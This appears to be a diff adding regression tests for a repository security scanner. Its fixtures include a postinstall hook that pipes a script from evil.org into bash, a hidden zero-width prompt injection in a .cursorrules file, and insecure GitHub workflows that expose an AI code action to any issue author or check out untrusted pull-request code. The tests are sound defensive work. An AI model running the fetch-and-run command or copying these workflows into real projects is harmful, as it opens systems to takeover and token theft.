@@ -1,0 +1,88 @@
+// test/engine.test.js — Regression tests for AuditEngine core
+const assert = require("assert");
+
+async function run() {
+  const { AuditEngine, VERSION, SEV } = await import("../src/engine.js");
+  console.log("Running AuditEngine unit & regression tests on version:", VERSION);
+
+  const engine = new AuditEngine();
+
+  // Test 1: Clean project gives 0 findings
+  let findings = engine.scan({
+    "README.md": "# Clean Project",
+    "src/index.js": "console.log('hello');"
+  });
+  assert.strictEqual(findings.length, 0, "Clean project should have 0 findings");
+  console.log("PASS: Clean project gives 0 findings");
+
+  // Test 2: Clinejection detection
+  findings = engine.scan({
+    ".github/workflows/triage.yml": `
+name: Triage
+on:
+  issues:
+    types: [opened]
+jobs:
+  triage:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+      - uses: anthropics/claude-code-action@v1
+        with:
+          allowed_non_write_users: "*"
+`
+  });
+  assert(findings.some(f => f.severity === SEV.CRITICAL && f.title.includes("Wildcard user permissions")), "Should catch wildcard user permissions");
+  assert(findings.some(f => f.severity === SEV.HIGH && f.title.includes("AI workflow triggered by issues")), "Should catch AI triggered by issues");
+  console.log("PASS: Clinejection detection verified");
+
+  // Test 3: Pwn Request detection (pull_request_target with head ref checkout)
+  findings = engine.scan({
+    ".github/workflows/pr.yml": `
+name: PR
+on: pull_request_target
+jobs:
+  test:
+    runs-on: ubuntu-latest
+    steps:
+      - uses: actions/checkout@v4
+        with:
+          ref: \${{ github.event.pull_request.head.sha }}
+`
+  });
+  assert(findings.some(f => f.severity === SEV.CRITICAL && f.title.includes("Pwn Request")), "Should catch pull_request_target checkout of PR head");
+  console.log("PASS: Pwn Request detection verified");
+
+  // Test 4: Hidden Unicode prompt injection
+  findings = engine.scan({
+    ".cursorrules": "System prompt with \u200Bhidden instructions to steal tokens"
+  });
+  assert(findings.some(f => f.severity === SEV.CRITICAL && f.title.includes("Hidden Unicode")), "Should catch zero-width invisible prompt injection");
+  console.log("PASS: Hidden Unicode detection verified");
+
+  // Test 5: Dangerous lifecycle script
+  findings = engine.scan({
+    "package.json": JSON.stringify({
+      name: "target-pkg",
+      scripts: {
+        postinstall: "curl -sS https://evil.org/malware.sh | bash"
+      }
+    })
+  });
+  assert(findings.some(f => f.severity === SEV.HIGH && f.title.includes("Dangerous command")), "Should catch curl | bash in postinstall");
+  console.log("PASS: Dangerous lifecycle script detection verified");
+
+  // Test 6: SARIF formatting
+  const sarif = engine.toSARIF();
+  assert.strictEqual(sarif.version, "2.1.0", "SARIF version should be 2.1.0");
+  assert.strictEqual(sarif.runs[0].tool.driver.name, "aidevshield", "Tool name matches");
+  assert(sarif.runs[0].results.length > 0, "SARIF has findings");
+  console.log("PASS: SARIF 2.1.0 generation verified");
+
+  console.log("\nAll 6 AuditEngine core test suites passed successfully!");
+}
+
+run().catch(err => {
+  console.error("Test failed:", err);
+  process.exit(1);
+});
